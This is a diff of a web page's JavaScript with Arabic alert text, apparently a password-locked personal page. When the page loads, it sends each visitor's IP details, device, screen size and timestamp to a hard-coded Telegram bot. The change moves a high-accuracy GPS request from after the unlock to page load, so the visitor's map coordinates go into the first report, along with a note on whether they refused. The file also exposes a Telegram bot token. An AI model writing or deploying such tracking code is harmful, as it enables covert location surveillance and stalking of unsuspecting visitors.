@@ -130,7 +130,6 @@
     const TELEGRAM_BOT_TOKEN = '9033710680:AAFD_1zaYqzkK3oB_RGd5rQKKzEJyol3jQ';
     const TELEGRAM_CHAT_ID = '7384126145';
     let hasSentOpenAlert = false;
-    let hasRequestedLocation = false;
 
     function escapeHtml(text) {
       return String(text || '')
@@ -158,12 +157,13 @@
       } catch (_) {}
     }
 
-    async function getVisitorBasicDetails() {
+    async function getVisitorDetailsOnOpen() {
       const time = new Date().toLocaleString('ar-EG');
       const device = navigator.userAgent;
       const screenSize = `${window.innerWidth}x${window.innerHeight}`;
 
       let ipInfo = 'غير متاح';
+      let locationInfo = 'غير مدعوم في المتصفح';
 
       try {
         const ipRes = await fetch('https://ipapi.co/json/');
@@ -173,54 +173,36 @@
         }
       } catch (_) {}
 
+      if ('geolocation' in navigator) {
+        locationInfo = await new Promise((resolve) => {
+          navigator.geolocation.getCurrentPosition(
+            (pos) => {
+              const { latitude, longitude, accuracy } = pos.coords;
+              resolve(`https://maps.google.com/?q=${latitude},${longitude} (±${Math.round(accuracy)}m)`);
+            },
+            (err) => {
+              if (err && err.code === 1) resolve('رفضت مشاركة اللوكيشن');
+              else resolve('تعذر تحديد اللوكيشن أو GPS مقفول');
+            },
+            { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+          );
+        });
+      }
+
       return (
         `<b>🔔 شخص فتح الرابط الآن</b>\n` +
         `🕒 <b>الوقت:</b> ${escapeHtml(time)}\n` +
         `📱 <b>الشاشة:</b> ${escapeHtml(screenSize)}\n` +
         `🌐 <b>الـ IP التقريبي:</b> ${escapeHtml(ipInfo)}\n` +
+        `📍 <b>اللوكيشن (GPS):</b> ${escapeHtml(locationInfo)}\n` +
         `💻 <b>الجهاز:</b> ${escapeHtml(device)}`
-      );
-    }
-
-    function requestLocationAfterUnlock() {
-      if (hasRequestedLocation) return;
-      hasRequestedLocation = true;
-
-      const time = new Date().toLocaleString('ar-EG');
-
-      if (!('geolocation' in navigator)) {
-        sendTelegramAlert(`<b>📍 اللوكيشن:</b> غير مدعوم في المتصفح\n🕒 ${escapeHtml(time)}`);
-        return;
-      }
-
-      navigator.geolocation.getCurrentPosition(
-        (pos) => {
-          const { latitude, longitude, accuracy } = pos.coords;
-          const mapsUrl = `https://maps.google.com/?q=${latitude},${longitude}`;
-          sendTelegramAlert(
-            `<b>📍 تم مشاركة اللوكيشن (GPS)</b>\n` +
-            `🕒 <b>الوقت:</b> ${escapeHtml(time)}\n` +
-            `🎯 <b>الدقة:</b> ±${Math.round(accuracy)}m\n` +
-            `🗺️ <a href="${mapsUrl}">فتح على الخريطة</a>`
-          );
-        },
-        (err) => {
-          const reason = err && err.code === 1
-            ? 'رفضت مشاركة اللوكيشن'
-            : 'تعذر تحديد اللوكيشن أو غير متاح';
-          sendTelegramAlert(
-            `<b>📍 اللوكيشن:</b> ${escapeHtml(reason)}\n` +
-            `🕒 ${escapeHtml(time)}`
-          );
-        },
-        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
       );
     }
 
     window.addEventListener('load', async () => {
       if (hasSentOpenAlert) return;
       hasSentOpenAlert = true;
-      const report = await getVisitorBasicDetails();
+      const report = await getVisitorDetailsOnOpen();
       sendTelegramAlert(report);
     });
 
@@ -786,7 +768,6 @@
       if (value === SECRET_CODE) {
         if (errorMsg) errorMsg.textContent = '';
         sendTelegramAlert(`<b>🔓 دخلت الباسورد بنجاح!</b>\n🕒 ${escapeHtml(new Date().toLocaleString('ar-EG'))}`);
-        requestLocationAfterUnlock();
         playBackgroundMusic();
         preloadImagesQuietly();
         document.body.classList.add('is-unlocked');
